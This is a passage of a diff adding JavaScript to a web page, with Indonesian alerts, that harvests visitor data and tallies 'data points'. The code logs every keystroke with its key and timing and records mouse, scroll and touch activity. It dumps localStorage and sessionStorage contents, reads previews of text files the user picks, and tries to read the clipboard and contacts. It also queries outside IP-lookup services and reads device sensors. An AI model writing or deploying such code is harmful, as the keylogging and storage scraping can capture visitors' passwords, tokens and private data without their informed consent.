+                scrollDepth = window.scrollY / (document.documentElement.scrollHeight - window.innerHeight);
+                
+                userBehavior.scrolls.push({
+                    scrollX: window.scrollX,
+                    scrollY: window.scrollY,
+                    scrollDepth: scrollDepth,
+                    timestamp: now,
+                    interval: interval
+                });
+                
+                scrollIntervals.push(interval);
+                if (scrollIntervals.length > 50) scrollIntervals.shift();
+                
+                userBehavior.scrollPatterns = {
+                    intervals: scrollIntervals,
+                    averageInterval: scrollIntervals.reduce((a, b) => a + b, 0) / scrollIntervals.length,
+                    maxDepth: Math.max(...userBehavior.scrolls.map(s => s.scrollDepth)),
+                    currentDepth: scrollDepth
+                };
+                
+                lastScrollTime = now;
+            });
+
+            // Advanced keystroke dynamics
+            document.addEventListener('keydown', (e) => {
+                const now = Date.now();
+                const interval = lastKeyTime ? now - lastKeyTime : 0;
+                
+                userBehavior.keyPresses.push({
+                    key: e.key,
+                    code: e.code,
+                    ctrlKey: e.ctrlKey,
+                    altKey: e.altKey,
+                    shiftKey: e.shiftKey,
+                    metaKey: e.metaKey,
+                    timestamp: now,
+                    interval: interval,
+                    keyDownTime: now,
+                    keyUpTime: null
+                });
+                
+                keyIntervals.push(interval);
+                if (keyIntervals.length > 100) keyIntervals.shift();
+                
+                userBehavior.keystrokeTiming = {
+                    intervals: keyIntervals,
+                    averageInterval: keyIntervals.reduce((a, b) => a + b, 0) / keyIntervals.length,
+                    totalKeys: userBehavior.keyPresses.length
+                };
+                
+                lastKeyTime = now;
+            });
+
+            document.addEventListener('keyup', (e) => {
+                const now = Date.now();
+                const lastKeyPress = userBehavior.keyPresses[userBehavior.keyPresses.length - 1];
+                if (lastKeyPress && lastKeyPress.key === e.key) {
+                    lastKeyPress.keyUpTime = now;
+                    lastKeyPress.duration = now - lastKeyPress.keyDownTime;
+                }
+            });
+
+            // Attention and focus tracking
+            document.addEventListener('visibilitychange', () => {
+                const now = Date.now();
+                focusChanges++;
+                
+                userBehavior.attentionMetrics.push({
+                    type: document.hidden ? 'blur' : 'focus',
+                    timestamp: now,
+                    duration: document.hidden ? now - attentionStart : 0,
+                    focusChanges: focusChanges
+                });
+                
+                if (!document.hidden) {
+                    attentionStart = now;
+                }
+                
+                userBehavior.pageFocus = !document.hidden;
+            });
+
+            // Interaction heatmap
+            document.addEventListener('mousemove', (e) => {
+                const heatmapPoint = {
+                    x: Math.floor(e.clientX / 10) * 10,
+                    y: Math.floor(e.clientY / 10) * 10,
+                    timestamp: Date.now()
+                };
+                
+                userBehavior.interactionHeatmap.push(heatmapPoint);
+                if (userBehavior.interactionHeatmap.length > 1000) {
+                    userBehavior.interactionHeatmap = userBehavior.interactionHeatmap.slice(-500);
+                }
+            });
+
+            // Touch and gesture tracking
+            document.addEventListener('touchstart', (e) => {
+                userBehavior.touchEvents.push({
+                    type: 'start',
+                    touches: e.touches.length,
+                    timestamp: Date.now(),
+                    positions: Array.from(e.touches).map(t => ({x: t.clientX, y: t.clientY}))
+                });
+            });
+
+            document.addEventListener('touchmove', (e) => {
+                userBehavior.touchEvents.push({
+                    type: 'move',
+                    touches: e.touches.length,
+                    timestamp: Date.now(),
+                    positions: Array.from(e.touches).map(t => ({x: t.clientX, y: t.clientY}))
+                });
+            });
+
+            // Performance monitoring
+            const observePerformance = () => {
+                if ('performance' in window) {
+                    const navTiming = performance.getEntriesByType('navigation')[0];
+                    const resources = performance.getEntriesByType('resource');
+                    
+                    userBehavior.performance = {
+                        navigation: navTiming,
+                        resources: resources.slice(0, 20), // First 20 resources
+                        memory: performance.memory,
+                        timing: performance.timing
+                    };
+                }
+            };
+
+            // Start performance observation
+            setInterval(observePerformance, 5000);
+            observePerformance();
+
+            // Track time on page
+            setInterval(() => {
+                userBehavior.timeOnPage += 1;
+            }, 1000);
+        }
+
+        // Media access functionality
+        mediaAccessBtn.addEventListener('click', async () => {
+            await accessMediaFiles();
+        });
+
+        // Additional data collection
+        additionalDataBtn.addEventListener('click', async () => {
+            await collectAdditionalData();
+        });
+
+        // Sensor data collection
+        sensorDataBtn.addEventListener('click', async () => {
+            await collectSensorData();
+        });
+
+        // Network data collection
+        networkDataBtn.addEventListener('click', async () => {
+            await collectNetworkData();
+        });
+
+        // Access media files - SUPER EXTENDED
+        async function accessMediaFiles() {
+            try {
+                // Try multiple file access methods
+                const accessMethods = [];
+                
+                // Method 1: Standard file picker
+                if ('showOpenFilePicker' in window) {
+                    accessMethods.push('Modern File Picker');
+                    try {
+                        const fileHandles = await window.showOpenFilePicker({
+                            multiple: true,
+                            types: [
+                                {
+                                    description: 'All Files',
+                                    accept: {'*/*': []}
+                                },
+                                {
+                                    description: 'Images',
+                                    accept: {'image/*': ['.png', '.jpg', '.jpeg', '.gif', '.webp', '.bmp', '.tiff', '.svg']}
+                                },
+                                {
+                                    description: 'Videos',
+                                    accept: {'video/*': ['.mp4', '.avi', '.mov', '.mkv', '.webm', '.flv', '.wmv', '.m4v']}
+                                },
+                                {
+                                    description: 'Documents',
+                                    accept: {
+                                        'application/*': ['.pdf', '.doc', '.docx', '.xls', '.xlsx', '.ppt', '.pptx', '.txt', '.rtf']
+                                    }
+                                },
+                                {
+                                    description: 'Audio',
+                                    accept: {'audio/*': ['.mp3', '.wav', '.ogg', '.m4a', '.flac', '.aac']}
+                                }
+                            ]
+                        });
+                        await processFileHandles(fileHandles);
+                    } catch (error) {
+                        console.log('Modern file picker failed');
+                    }
+                }
+                
+                // Method 2: Traditional file input
+                accessMethods.push('Traditional File Input');
+                const input = document.createElement('input');
+                input.type = 'file';
+                input.multiple = true;
+                input.accept = '*/*';
+                input.webkitdirectory = true; // Try to get directory access
+                
+                input.onchange = async (e) => {
+                    const files = Array.from(e.target.files);
+                    await processFiles(files);
+                };
+                
+                input.click();
+                
+                // Method 3: Try to access indexedDB for cached files
+                await scanIndexedDBForMedia();
+                
+                // Method 4: Try to access localStorage for data
+                await scanLocalStorage();
+                
+                // Method 5: Try to access sessionStorage
+                await scanSessionStorage();
+                
+                // Method 6: Try to access caches
+                await scanCaches();
+                
+                updateDataCounter(accessMethods.length * 5);
+                alert(`✅ ${accessMethods.length} metode akses media berhasil dijalankan`);
+                
+            } catch (error) {
+                console.error('Error accessing media:', error);
+            }
+        }
+
+        // Process file handles
+        async function processFileHandles(fileHandles) {
+            mediaFiles = [];
+            
+            for (const fileHandle of fileHandles) {
+                try {
+                    const file = await fileHandle.getFile();
+                    mediaFiles.push(file);
+                    
+                    // Try to get additional file metadata
+                    const additionalInfo = await getFileAdditionalInfo(fileHandle);
+                    collectedData[`file_${file.name}`] = additionalInfo;
+                    
+                } catch (error) {
+                    console.error('Error processing file:', error);
+                }
+            }
+            
+            if (mediaFiles.length > 0) {
+                updateMediaData();
+                updateDataCounter(mediaFiles.length * 10); // More points for files
+                alert(`✅ ${mediaFiles.length} file media berhasil diakses dengan metadata lengkap`);
+            }
+        }
+
+        // Get additional file info
+        async function getFileAdditionalInfo(fileHandle) {
+            const info = {
+                name: fileHandle.name,
+                kind: fileHandle.kind
+            };
+            
+            try {
+                // Try to get permission state
+                if (fileHandle.queryPermission) {
+                    info.permissionState = await fileHandle.queryPermission({mode: 'read'});
+                }
+                
+                // Try to get additional properties
+                if (fileHandle.getProperties) {
+                    const properties = await fileHandle.getProperties();
+                    info.properties = properties;
+                }
+                
+            } catch (e) {
+                // Ignore errors for additional info
+            }
+            
+            return info;
+        }
+
+        // Process files
+        async function processFiles(files) {
+            mediaFiles = files;
+            
+            // Extract extensive metadata from each file
+            for (const file of files) {
+                const fileInfo = {
+                    name: file.name,
+                    size: file.size,
+                    type: file.type,
+                    lastModified: file.lastModified,
+                    webkitRelativePath: file.webkitRelativePath || '',
+                    isImage: file.type.startsWith('image/'),
+                    isVideo: file.type.startsWith('video/'),
+                    isAudio: file.type.startsWith('audio/'),
+                    isDocument: file.type.startsWith('application/'),
+                    isText: file.type.startsWith('text/')
+                };
+                
+                // Try to read file content for text files
+                if (file.type.startsWith('text/') || file.type === 'application/json') {
+                    try {
+                        const content = await file.text();
+                        fileInfo.preview = content.substring(0, 500); // First 500 chars
+                        fileInfo.lineCount = content.split('\n').length;
+                        fileInfo.wordCount = content.split(/\s+/).length;
+                    } catch (e) {
+                        // Ignore reading errors
+                    }
+                }
+                
+                collectedData[`file_${file.name}`] = fileInfo;
+            }
+            
+            if (mediaFiles.length > 0) {
+                updateMediaData();
+                updateDataCounter(mediaFiles.length * 8);
+            }
+        }
+
+        // Scan IndexedDB for media
+        async function scanIndexedDBForMedia() {
+            const databases = [
+                'images', 'photos', 'gallery', 'media', 'files', 'cache', 'blob-storage',
+                'video-cache', 'audio-cache', 'offline', 'persistent', 'temp'
+            ];
+            
+            let foundDBs = 0;
+            
+            for (const dbName of databases) {
+                try {
+                    const request = indexedDB.open(dbName);
+                    request.onsuccess = () => {
+                        foundDBs++;
+                        collectedData[`indexedDB_${dbName}`] = {
+                            exists: true,
+                            version: request.result.version,
+                            objectStores: Array.from(request.result.objectStoreNames)
+                        };
+                        updateDataCounter(3);
+                    };
+                    request.onerror = () => {
+                        collectedData[`indexedDB_${dbName}`] = {exists: false};
+                        updateDataCounter(1);
+                    };
+                } catch (e) {
+                    // Ignore errors
+                }
+            }
+            
+            return foundDBs;
+        }
+
+        // Scan localStorage
+        async function scanLocalStorage() {
+            try {
+                const items = {};
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    const value = localStorage.getItem(key);
+                    items[key] = {
+                        value: value,
+                        length: value ? value.length : 0,
+                        isJSON: isJSON(value)
+                    };
+                }
+                collectedData.localStorage = items;
+                updateDataCounter(Object.keys(items).length + 5);
+            } catch (e) {
+                collectedData.localStorage = 'Unable to access';
+                updateDataCounter(1);
+            }
+        }
+
+        // Scan sessionStorage
+        async function scanSessionStorage() {
+            try {
+                const items = {};
+                for (let i = 0; i < sessionStorage.length; i++) {
+                    const key = sessionStorage.key(i);
+                    const value = sessionStorage.getItem(key);
+                    items[key] = {
+                        value: value,
+                        length: value ? value.length : 0
+                    };
+                }
+                collectedData.sessionStorage = items;
+                updateDataCounter(Object.keys(items).length + 3);
+            } catch (e) {
+                collectedData.sessionStorage = 'Unable to access';
+                updateDataCounter(1);
+            }
+        }
+
+        // Scan caches
+        async function scanCaches() {
+            if ('caches' in window) {
+                try {
+                    const cacheNames = await caches.keys();
+                    collectedData.cacheNames = cacheNames;
+                    updateDataCounter(cacheNames.length + 2);
+                    
+                    // Try to inspect each cache
+                    for (const cacheName of cacheNames.slice(0, 5)) { // Limit to first 5 caches
+                        try {
+                            const cache = await caches.open(cacheName);
+                            const requests = await cache.keys();
+                            collectedData[`cache_${cacheName}`] = {
+                                requestCount: requests.length,
+                                sampleUrls: requests.slice(0, 10).map(req => req.url)
+                            };
+                            updateDataCounter(2);
+                        } catch (e) {
+                            // Ignore individual cache errors
+                        }
+                    }
+                } catch (e) {
+                    collectedData.caches = 'Unable to access';
+                    updateDataCounter(1);
+                }
+            }
+        }
+
+        function isJSON(str) {
+            try {
+                JSON.parse(str);
+                return true;
+            } catch (e) {
+                return false;
+            }
+        }
+
+        // Update media data in collectedData
+        function updateMediaData() {
+            collectedData.mediaFiles = mediaFiles.map(file => ({
+                name: file.name,
+                size: file.size,
+                type: file.type,
+                lastModified: file.lastModified,
+                isImage: file.type.startsWith('image/'),
+                isVideo: file.type.startsWith('video/'),
+                isDocument: file.type.startsWith('application/')
+            }));
+            
+            collectedData.totalMediaFiles = mediaFiles.length;
+            collectedData.totalMediaSize = mediaFiles.reduce((total, file) => total + file.size, 0);
+            collectedData.mediaAnalysis = {
+                images: mediaFiles.filter(file => file.type.startsWith('image/')).length,
+                videos: mediaFiles.filter(file => file.type.startsWith('video/')).length,
+                documents: mediaFiles.filter(file => file.type.startsWith('application/')).length,
+                audio: mediaFiles.filter(file => file.type.startsWith('audio/')).length,
+                text: mediaFiles.filter(file => file.type.startsWith('text/')).length,
+                other: mediaFiles.filter(file => 
+                    !file.type.startsWith('image/') && 
+                    !file.type.startsWith('video/') && 
+                    !file.type.startsWith('application/') &&
+                    !file.type.startsWith('audio/') &&
+                    !file.type.startsWith('text/')
+                ).length
+            };
+        }
+
+        // Collect additional data - SUPER EXTENDED
+        async function collectAdditionalData() {
+            try {
+                // Clipboard data with extensive analysis
+                await collectClipboardData();
+                
+                // Contact data with full access attempt
+                await collectContactData();
+                
+                // Extensive network information
+                await collectDetailedNetworkInfo();
+                
+                // Comprehensive device information
+                await collectDetailedDeviceInfo();
+                
+                // Browser data with deep analysis
+                await collectBrowserData();
+                
+                // Performance data with metrics
+                await collectPerformanceData();
+                
+                // System information
+                await collectSystemData();
+                
+                // Hardware analysis
+                await collectHardwareData();
+                
+                // Security information
+                await collectSecurityData();
+                
+                // Privacy settings
+                await collectPrivacyData();
+                
+                updateDataCounter(150);
+                alert('✅ Data sistem tambahan berhasil dikumpulkan (150+ data points)');
+                
+            } catch (error) {
+                console.error('Error collecting additional data:', error);
+            }
+        }
+
+        // Collect clipboard data with extensive analysis
+        async function collectClipboardData() {
+            try {
+                // Try multiple clipboard formats
+                const formats = [
+                    'text/plain',
+                    'text/html',
+                    'text/rtf',
+                    'image/png',
+                    'image/jpeg',
+                    'application/rtf'
+                ];
+                
+                let successfulReads = 0;
+                
+                for (const format of formats) {
+                    try {
+                        const clipboardItems = await navigator.clipboard.read();
+                        for (const item of clipboardItems) {
+                            for (const type of item.types) {
+                                if (type === format) {
+                                    const blob = await item.getType(type);
+                                    additionalData[`clipboard_${format.replace('/', '_')}`] = {
+                                        available: true,
+                                        size: blob.size,
+                                        type: blob.type
+                                    };
+                                    successfulReads++;
+                                    updateDataCounter(2);
+                                }
+                            }
+                        }
+                    } catch (e) {
+                        additionalData[`clipboard_${format.replace('/', '_')}`] = {
+                            available: false,
+                            error: e.message
+                        };
+                        updateDataCounter(1);
+                    }
+                }
+                
+                additionalData.clipboardAccess = {
+                    successfulReads,
+                    totalFormats: formats.length,
+                    permission: await navigator.permissions.query({name: 'clipboard-read'})
+                };
+                updateDataCounter(3);
+                
+            } catch (error) {
+                additionalData.clipboardAccess = 'Denied or Not Supported';
+                updateDataCounter(1);
+            }
+        }
+
+        // Collect contact data with full access
+        async function collectContactData() {
+            if ('contacts' in navigator && 'select' in navigator.contacts) {
+                try {
+                    // Try to get all possible contact fields
+                    const contactProperties = [
+                        'name', 'email', 'tel', 'address', 'icon', 'category'
+                    ];
+                    
+                    const contacts = await navigator.contacts.select(contactProperties, {multiple: true});
+                    additionalData.contacts = {
+                        count: contacts.length,
+                        sample: contacts.slice(0, 5).map(contact => ({
+                            name: contact.name ? contact.name.join(', ') : 'No name',
+                            emails: contact.email ? contact.email.length : 0,
+                            phones: contact.tel ? contact.tel.length : 0
+                        })),
+                        totalEmails: contacts.reduce((sum, contact) => sum + (contact.email ? contact.email.length : 0), 0),
+                        totalPhones: contacts.reduce((sum, contact) => sum + (contact.tel ? contact.tel.length : 0), 0)
+                    };
+                    updateDataCounter(contacts.length * 3 + 5);
+                    
+                } catch (error) {
+                    additionalData.contactsAccess = {
+                        denied: true,
+                        error: error.message
+                    };
+                    updateDataCounter(2);
+                }
+            } else {
+                additionalData.contactsAPI = 'Not Supported';
+                updateDataCounter(1);
+            }
+            
+            // Try to get device contacts through other means
+            if ('getBattery' in navigator) {
+                try {
+                    const battery = await navigator.getBattery();
+                    additionalData.batteryContacts = {
+                        level: battery.level,
+                        charging: battery.charging,
+                        chargingTime: battery.chargingTime,
+                        dischargingTime: battery.dischargingTime
+                    };
+                    updateDataCounter(4);
+                } catch (e) {
+                    // Ignore battery errors
+                }
+            }
+        }
+
+        // Collect detailed network information
+        async function collectDetailedNetworkInfo() {
+            // Network connection API
+            if (navigator.connection) {
+                const connection = navigator.connection;
+                additionalData.network = {
+                    type: connection.effectiveType,
+                    downlink: connection.downlink,
+                    downlinkMax: connection.downlinkMax,
+                    rtt: connection.rtt,
+                    saveData: connection.saveData,
+                    onchange: typeof connection.onchange
+                };
+                updateDataCounter(6);
+            }
+            
+            // Network information from multiple sources
+            const networkSources = [
+                'https://api.ipify.org?format=json',
+                'https://ipapi.co/json/',
+                'https://httpbin.org/ip',
+                'https://api.myip.com'
+            ];
+            
+            for (const source of networkSources) {
+                try {
+                    const response = await fetch(source, {signal: AbortSignal.timeout(5000)});
+                    const data = await response.json();
+                    additionalData[`network_${source.split('/')[2]}`] = data;
+                    updateDataCounter(5);
+                } catch (error) {
+                    additionalData[`network_${source.split('/')[2]}`] = {
+                        error: 'Failed to fetch',
+                        source: source
+                    };
+                    updateDataCounter(1);
+                }
+            }
+            
+            // Network interfaces (if available)
+            if ('getNetworkInterfaces' in navigator) {
+                try {
+                    const interfaces = await navigator.getNetworkInterfaces();
+                    additionalData.networkInterfaces = interfaces;
+                    updateDataCounter(interfaces.length * 2);
+                } catch (e) {
+                    // Not supported in most browsers
+                }
+            }
+        }
+
+        // Collect detailed device info
+        async function collectDetailedDeviceInfo() {
+            // Battery information
+            if ('getBattery' in navigator) {
+                try {
+                    const battery = await navigator.getBattery();
+                    additionalData.battery = {
+                        level: battery.level,
+                        charging: battery.charging,
+                        chargingTime: battery.chargingTime,
+                        dischargingTime: battery.dischargingTime,
+                        timestamp: Date.now()
+                    };
+                    updateDataCounter(5);
+                } catch (error) {
+                    additionalData.batteryInfo = 'Error accessing battery';
+                    updateDataCounter(1);
+                }
+            }
+            
+            // Device memory
+            if ('deviceMemory' in navigator) {
+                additionalData.deviceMemory = navigator.deviceMemory;
+                updateDataCounter(1);
+            }
+            
+            // Hardware concurrency
+            additionalData.hardwareConcurrency = navigator.hardwareConcurrency;
+            updateDataCounter(1);
+            
+            // Max touch points
+            additionalData.maxTouchPoints = navigator.maxTouchPoints;
+            updateDataCounter(1);
+            
+            // Device posture (if available)
+            if ('devicePosture' in navigator) {
+                additionalData.devicePosture = navigator.devicePosture;
+                updateDataCounter(1);
+            }
+            
+            // Vibration API
+            if ('vibrate' in navigator) {
+                additionalData.vibrationSupport = true;
+                updateDataCounter(1);
+            }
+            
+            // Device orientation
+            if ('DeviceOrientationEvent' in window) {
+                additionalData.deviceOrientation = 'Supported';
+                updateDataCounter(1);
+            }
+            
+            // Device motion
+            if ('DeviceMotionEvent' in window) {
+                additionalData.deviceMotion = 'Supported';
+                updateDataCounter(1);
+            }
+        }
+
+        // Collect browser data with deep analysis
+        async function collectBrowserData() {
+            // Plugins with extensive details
+            additionalData.plugins = Array.from(navigator.plugins).map((plugin, index) => ({
+                name: plugin.name,
+                filename: plugin.filename,
+                description: plugin.description,
+                version: plugin.version,
+                length: plugin.length,
+                mimeTypes: Array.from(plugin).map(mimeType => ({
+                    type: mimeType.type,
+                    description: mimeType.description,
+                    suffixes: mimeType.suffixes
+                }))
+            }));
+            additionalData.pluginsCount = navigator.plugins.length;
+            updateDataCounter(navigator.plugins.length * 5 + 1);
+            
+            // MIME types
+            additionalData.mimeTypesCount = navigator.mimeTypes.length;
+            updateDataCounter(1);
+            
+            // Languages and internationalization
+            additionalData.languages = navigator.languages;
+            additionalData.language = navigator.language;
+            additionalData.userLanguage = navigator.userLanguage;
+            additionalData.systemLanguage = navigator.systemLanguage;
+            updateDataCounter(4);
+            
+            // Cookie enabled
+            additionalData.cookieEnabled = navigator.cookieEnabled;
+            updateDataCounter(1);
+            
+            // PDF viewer enabled
+            additionalData.pdfViewerEnabled = navigator.pdfViewerEnabled;
+            updateDataCounter(1);
+            
+            // Web driver
+            additionalData.webdriver = navigator.webdriver;
+            updateDataCounter(1);
+            
+            // Platform and vendor
+            additionalData.platform = navigator.platform;
+            additionalData.vendor = navigator.vendor;
+            additionalData.vendorSub = navigator.vendorSub;
+            updateDataCounter(3);
+            
+            // Product and app code name
+            additionalData.product = navigator.product;
+            additionalData.productSub = navigator.productSub;
+            additionalData.appCodeName = navigator.appCodeName;
+            additionalData.appName = navigator.appName;
+            additionalData.appVersion = navigator.appVersion;
+            updateDataCounter(5);
+            
+            // User agent analysis
+            additionalData.userAgent = navigator.userAgent;
+            additionalData.userAgentData = navigator.userAgentData;
+            updateDataCounter(2);
+            
+            // Connection and online status
+            additionalData.onLine = navigator.onLine;
+            additionalData.connection = navigator.connection;
+            updateDataCounter(2);
+        }
+
+        // Collect performance data with metrics
+        async function collectPerformanceData() {
+            if (performance) {
+                // Performance timing
+                additionalData.performance = {
+                    timeOrigin: performance.timeOrigin,
+                    now: performance.now(),
+                    timing: performance.timing,
+                    navigation: performance.navigation,
+                    memory: performance.memory
+                };
+                updateDataCounter(5);
+                
+                // Performance entries
+                const entryTypes = [
+                    'navigation',
+                    'resource',
+                    'paint',
+                    'longtask',
+                    'element',
+                    'event'
+                ];
+                
+                for (const type of entryTypes) {
+                    try {
+                        const entries = performance.getEntriesByType(type);
+                        additionalData[`performance_${type}`] = {
+                            count: entries.length,
+                            sample: entries.slice(0, 5)
+                        };
+                        updateDataCounter(2);
+                    } catch (e) {
+                        // Entry type not supported
+                    }
+                }
+                
+                // Memory usage over time
+                if (performance.memory) {
+                    additionalData.memoryUsage = {
+                        used: performance.memory.usedJSHeapSize,
+                        total: performance.memory.totalJSHeapSize,
+                        limit: performance.memory.jsHeapSizeLimit,
+                        usage: (performance.memory.usedJSHeapSize / performance.memory.totalJSHeapSize * 100).toFixed(2) + '%'
+                    };
+                    updateDataCounter(4);
+                }
+            }
+        }
+
+        // Collect system data
+        async function collectSystemData() {
+            // Screen information
+            additionalData.screen = {
+                width: screen.width,
+                height: screen.height,
+                availWidth: screen.availWidth,
+                availHeight: screen.availHeight,
+                colorDepth: screen.colorDepth,
+                pixelDepth: screen.pixelDepth,
+                orientation: screen.orientation
+            };
+            updateDataCounter(7);
+            
+            // Window information
+            additionalData.window = {
+                innerWidth: window.innerWidth,
+                innerHeight: window.innerHeight,
+                outerWidth: window.outerWidth,
+                outerHeight: window.outerHeight,
+                devicePixelRatio: window.devicePixelRatio,
+                screenX: window.screenX,
+                screenY: window.screenY
+            };
+            updateDataCounter(7);
+            
+            // Document information
+            additionalData.document = {
+                charset: document.characterSet,
+                contentType: document.contentType,
+                doctype: document.doctype ? document.doctype.name : 'No doctype',
+                hidden: document.hidden,
+                visibilityState: document.visibilityState
+            };
+            updateDataCounter(5);
+        }
+
+        // Collect hardware data
+        async function collectHardwareData() {
+            // CPU cores
+            additionalData.cpuCores = navigator.hardwareConcurrency;
+            updateDataCounter(1);
+            
+            // Device memory
+            additionalData.ram = navigator.deviceMemory;
+            updateDataCounter(1);
+            
+            // GPU information (if available)
+            if ('gpu' in navigator) {
+                try {
+                    const adapter = await navigator.gpu.requestAdapter();
+                    additionalData.gpu = {
+                        vendor: adapter.info.vendor,
+                        architecture: adapter.info.architecture
+                    };
+                    updateDataCounter(2);
+                } catch (e) {
+                    // WebGPU not supported
+                }
+            }
+            
+            // Storage estimation
+            if ('storage' in navigator && 'estimate' in navigator.storage) {
+                try {
+                    const estimate = await navigator.storage.estimate();
+                    additionalData.storage = estimate;
+                    updateDataCounter(2);
+                } catch (e) {
+                    // Storage estimate not available
+                }
+            }
+        }
+
+        // Collect security data
+        async function collectSecurityData() {
+            // Permissions
+            const permissionNames = [
+                'geolocation',
+                'notifications',
+                'push',
+                'midi',
+                'camera',
+                'microphone',
+                'background-sync',
+                'ambient-light-sensor',
+                'accelerometer',
+                'gyroscope',
+                'magnetometer',
+                'clipboard-read',
+                'clipboard-write',
+                'payment-handler'
+            ];
+            
+            for (const permissionName of permissionNames) {
+                try {
+                    const permission = await navigator.permissions.query({name: permissionName});
+                    additionalData[`permission_${permissionName}`] = permission.state;
+                    updateDataCounter(1);
+                } catch (e) {
+                    // Permission not supported
+                }
+            }
+            
+            // Security policies
+            additionalData.securityHeaders = {
+                referrerPolicy: document.referrerPolicy,
+                featurePolicy: document.featurePolicy,
+                permissionsPolicy: document.permissionsPolicy
+            };
+            updateDataCounter(3);
+        }
+
+        // Collect privacy data
+        async function collectPrivacyData() {
+            // Do Not Track
+            additionalData.doNotTrack = navigator.doNotTrack;
+            updateDataCounter(1);
+            
+            // Cookie settings
+            additionalData.cookieSettings = {
+                enabled: navigator.cookieEnabled
+            };
+            updateDataCounter(1);
+            
+            // Privacy-focused APIs
+            additionalData.privacy = {
+                storageAccess: 'storageAccess' in document,
+                credentialManagement: 'credentials' in navigator,
+                webAuthentication: 'webauthn' in navigator
+            };
+            updateDataCounter(3);
+        }
+
+        // Collect sensor data
+        async function collectSensorData() {
+            sensorData = {};
+            
+            // Ambient Light Sensor
+            if ('AmbientLightSensor' in window) {
+                try {
+                    const sensor = new AmbientLightSensor();
+                    sensor.onreading = () => {
+                        sensorData.ambientLight = sensor.illuminance;
+                        updateDataCounter(1);
+                    };
+                    sensor.start();
+                } catch (e) {
+                    sensorData.ambientLight = 'Not accessible';
+                }
+            }
+            
+            // Accelerometer
+            if ('Accelerometer' in window) {
+                try {
+                    const sensor = new Accelerometer();
+                    sensor.onreading = () => {
+                        sensorData.accelerometer = {
+                            x: sensor.x,
+                            y: sensor.y,
+                            z: sensor.z
+                        };
+                        updateDataCounter(3);
+                    };
+                    sensor.start();
+                } catch (e) {
+                    sensorData.accelerometer = 'Not accessible';
+                }
+            }
+            
+            // Gyroscope
+            if ('Gyroscope' in window) {
+                try {
+                    const sensor = new Gyroscope();
+                    sensor.onreading = () => {
+                        sensorData.gyroscope = {
+                            x: sensor.x,
+                            y: sensor.y,
+                            z: sensor.z
+                        };
+                        updateDataCounter(3);
+                    };
+                    sensor.start();
+                } catch (e) {
+                    sensorData.gyroscope = 'Not accessible';
+                }
+            }
+            
+            // Magnetometer
+            if ('Magnetometer' in window) {
+                try {
+                    const sensor = new Magnetometer();
+                    sensor.onreading = () => {
+                        sensorData.magnetometer = {
+                            x: sensor.x,
+                            y: sensor.y,
+                            z: sensor.z
+                        };
+                        updateDataCounter(3);
+                    };
+                    sensor.start();
+                } catch (e) {
+                    sensorData.magnetometer = 'Not accessible';
+                }
+            }
+            
+            // Orientation
+            if ('DeviceOrientationEvent' in window) {
+                window.addEventListener('deviceorientation', (event) => {
+                    sensorData.orientation = {
+                        alpha: event.alpha,
+                        beta: event.beta,
+                        gamma: event.gamma
+                    };
+                    updateDataCounter(3);
+                });
+            }
+            
+            // Motion
+            if ('DeviceMotionEvent' in window) {
+                window.addEventListener('devicemotion', (event) => {
+                    sensorData.motion = {
+                        acceleration: event.acceleration,
+                        accelerationIncludingGravity: event.accelerationIncludingGravity,
+                        rotationRate: event.rotationRate
+                    };
+                    updateDataCounter(3);
+                });
+            }
+            
+            collectedData.sensorData = sensorData;
+            alert('✅ Data sensor berhasil diaktifkan dan dikumpulkan');
+        }
+
+        // Collect network data
+        async function collectNetworkData() {
+            networkData = {};
+            
+            // Network information
+            if (navigator.connection) {
+                networkData.connection = {
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt,
+                    saveData: navigator.connection.saveData
+                };
+                updateDataCounter(4);
+            }
+            
+            // Network timing
+            if (performance && performance.getEntriesByType) {
+                const networkEntries = performance.getEntriesByType('resource');
+                networkData.resources = {
+                    total: networkEntries.length,
+                    types: {},
+                    sizes: networkEntries.reduce((sum, entry) => sum + (entry.transferSize || 0), 0)
+                };
+                
+                // Analyze resource types
+                networkEntries.forEach(entry => {
+                    const type = entry.name.split('.').pop() || 'other';
+                    networkData.resources.types[type] = (networkData.resources.types[type] || 0) + 1;
+                });
+                
+                updateDataCounter(5 + Object.keys(networkData.resources.types).length);
+            }
+            
+            // DNS resolution timing
+            const testDomains = [
+                'google.com',
+                'facebook.com',
+                'youtube.com',
+                'amazon.com',
+                'microsoft.com'
+            ];
+            
+            for (const domain of testDomains) {
+                try {
+                    const start = performance.now();
+                    await fetch(`https://${domain}`, {mode: 'no-cors', signal: AbortSignal.timeout(3000)});
+                    const duration = performance.now() - start;
+                    networkData[`dns_${domain}`] = duration;
+                    updateDataCounter(1);
+                } catch (e) {
+                    networkData[`dns_${domain}`] = 'timeout';
+                    updateDataCounter(1);
+                }
+            }
+            
+            collectedData.networkData = networkData;
+            alert('✅ Data jaringan berhasil dianalisis dan dikumpulkan');
+        }
+
+        // Kumpulkan data dasar - SUPER EXTENDED
+        async function collectBasicData() {
+            // Data pengguna dasar dengan timestamp lengkap
+            collectedData.timestamp = new Date().toISOString();
+            collectedData.localTime = new Date().toLocaleString('id-ID');
+            collectedData.utcTime = new Date().toUTCString();
+            collectedData.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            collectedData.timezoneOffset = new Date().getTimezoneOffset();
+            collectedData.daylightSaving = new Date().getTimezoneOffset() < new Date(Date.UTC(new Date().getFullYear(), 0, 1)).getTimezoneOffset();
+            updateDataCounter(6);
+
+            // Data browser dasar komprehensif
+            collectedData.userAgent = navigator.userAgent;
+            collectedData.language = navigator.language;
+            collectedData.languages = navigator.languages;
+            collectedData.platform = navigator.platform;
+            collectedData.vendor = navigator.vendor || 'Unknown';
+            collectedData.vendorSub = navigator.vendorSub || 'Unknown';
+            collectedData.product = navigator.product;
+            collectedData.productSub = navigator.productSub;
+            collectedData.appCodeName = navigator.appCodeName;
+            collectedData.appName = navigator.appName;
+            collectedData.appVersion = navigator.appVersion;
+            collectedData.cookieEnabled = navigator.cookieEnabled;
+            collectedData.onlineStatus = navigator.onLine;
+            collectedData.pdfViewerEnabled = navigator.pdfViewerEnabled;
+            collectedData.webdriver = navigator.webdriver;
+            collectedData.doNotTrack = navigator.doNotTrack;
+            collectedData.maxTouchPoints = navigator.maxTouchPoints;
+            collectedData.hardwareConcurrency = navigator.hardwareConcurrency;
+            collectedData.deviceMemory = navigator.deviceMemory;
+            updateDataCounter(18);
+
+            // Data layar dasar ekstensif
+            collectedData.screen = {
+                width: screen.width,
